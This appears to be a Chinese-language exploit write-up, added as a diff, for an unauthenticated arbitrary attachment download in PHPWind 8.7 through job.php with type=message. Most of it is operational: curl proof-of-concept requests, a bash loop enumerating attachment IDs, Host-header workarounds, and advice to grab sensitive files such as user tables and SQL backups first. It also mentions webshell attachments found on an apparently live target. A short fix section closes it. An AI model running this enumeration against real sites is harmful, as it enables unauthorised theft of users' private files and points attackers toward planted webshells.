@@ -1,0 +1,87 @@
+# PHPWind 8.7 job.php / download.php `action=download&type=message` 零鉴权读任意附件
+
+## 原理
+下载入口把 `$type` 交给 `getDownloadFactory($type)` 分发到**不同的下载器类**，各类鉴权强度天差地别 ——
+`$type` 实质是"选择校验强度"，而不是"限定数据源"：
+
+| type | 类 | 鉴权 |
+|---|---|---|
+| （空）/ 其它 | `threadDownload` | **8 道**：attachurl 非空且无 `..` / `is_readable` / `geturl` 有效 / 版块 allowdownload / 组 `_G['allowdownload']` / checkDownloadCredit / checkNeedCredit |
+| `message` | `messageDownload` | **0 道** |
+| `active` | `activeDownload` | **0 道**（查 `pw_actattachs`，很多站点该表为空） |
+
+`messageDownload::init()` 只做 `SELECT * FROM pw_attachs WHERE aid=<int>`，
+`execute()` 仅判 `empty($attach)` 与 `geturl()`；**不判登录、不判所有者、不判版块、不判积分**。
+
+## 源码位置（PHPWind 8.7）
+- `actions/job/download.php:156-167` `getDownloadFactory($type)` 分发
+- `actions/job/download.php:188-214` `messageDownload`（0 校验）
+- `actions/job/download.php:216-242` `activeDownload`（0 校验）
+- `actions/job/download.php:460-485` `threadDownload::check()`（8 校验）
+
+## 入口形式（同一 handler 的两个前端）
+两种写法等价，遇到哪个能用用哪个：
+```
+/job.php?action=download&aid=<N>&type=message      # 本次命中
+/download.php?action=download&aid=<N>&type=message
+```
+
+## 前置条件
+- 目标为 PHPWind 8.7（页面 meta generator 形如 `phpwind v8.7(20111109)`；robots.txt 亦可佐证）。
+- **不需要任何 Cookie / 登录态**。
+- 若目标在边缘设备 / 反代之后：Host 头可能必须与绑定域名一致，个别实例**还要求带尾点**（`vip2.example.com.`），
+  否则 TCP 连接直接被 RST（Windows 下 10054）。先用带尾点和不带尾点各发一发定基线。
+
+## POC（游客，无 Cookie）
+```bash
+# 单发：只看响应头
+curl -sS --noproxy '*' -D - -o /dev/null \
+  -H 'Host: <目标域名>.' \
+  "http://<TARGET>/job.php?action=download&aid=1&type=message"
+```
+期望：
+```
+HTTP/1.1 200 OK
+Content-Type: image/gif
+Content-Disposition: attachment; filename="one.gif"
+Content-Length: 43
+```
+**判据 = 出现 `Content-Disposition: attachment; filename="..."`**，原始文件名直接泄露。
+
+## 枚举 aid
+```bash
+for i in $(seq 1 800); do
+  hdr=$(curl -sS --noproxy '*' -o /dev/null -D - \
+        -H 'Host: <目标域名>.' \
+        "http://<TARGET>/job.php?action=download&aid=$i&type=message")
+  echo "$hdr" | grep -qi 'Content-Disposition: attachment' \
+    && echo "HIT aid=$i  $(echo "$hdr" | tr -d '\r' | grep -Ei 'filename|Content-Length' | tr '\n' ' ')"
+done
+```
+未命中的统一为提示页（该实例固定约 26330B、无 Content-Disposition），按体积也能秒判。
+
+## 对照实验（证明是"通道缺鉴权"而非"附件本来公开"）
+同一 aid 换成 `type=thread`：无 Content-Disposition、正文为提示页（该实例 26497B）→ 被 8 道校验拦下。
+
+## 常见失败原因
+| 现象 | 原因 / 处理 |
+|---|---|
+| 连接被 RST / 10054，或 000 | Host 头不对：先试带尾点 `<域名>.`，再试纯 IP + Host；确认 curl 加了 `--noproxy '*'`（环境代理会静默改道，见 KB 条目「出口 IP 与 Host 头是两个独立变量」） |
+| 200 但体积固定约 26KB、无 disposition | 该 aid 不存在（或已被删）；继续枚举，不要判漏洞不存在 |
+| 全部 aid 都无 disposition | ① 附件表真的为空；② 入口不是 8.7 的 job/download 路由（换 `download.php?action=download`）；③ 目标不是 PHPWind 或已打补丁（messageDownload 补了 check） |
+| `type=active` 全部落空 | 正常：`pw_actattachs` 多数站点为空，不代表漏洞不成立，以 `type=message` 为准 |
+| 命中但内容是提示页 HTML | 体积判据误判，必须校验 `Content-Disposition` 头而不是只看 200 |
+
+## 命中后的价值
+- `Content-Disposition` 给出**原始文件名**（业务语义，如 `用户表.xls`、`备份.sql`），可直接定位敏感数据。
+- 附件目录里可能存在**图片马**：本次 aid 6/7 的响应体为 `GIF89a` 头 + `<?php ... system($_REQUEST['cmd']) ...`，
+  说明附件存储路径存在可执行 PHP 内容 —— 若能拿到该目录的可访问 URL（或后续找到写入点），即构成落地/驻留线索。
+- 附件常含配置、导出数据、二维码、内部通讯录等，按文件名挑选优先下载。
+
+## 影响
+非预期读取任意附件（含他人附件、付费/积分受限附件）+ 原始文件名泄露；配合文件名可定位业务数据，
+并可据此发现附件目录中的可执行内容。
+
+## 修复建议
+在 `messageDownload` / `activeDownload` 的 `init()`/`execute()` 中补齐与 `threadDownload::check()` 等价的鉴权
+（登录态、所有者或版块/组权限、积分校验），或强制 `$type` 只作为数据源白名单并统一走 `check()`。
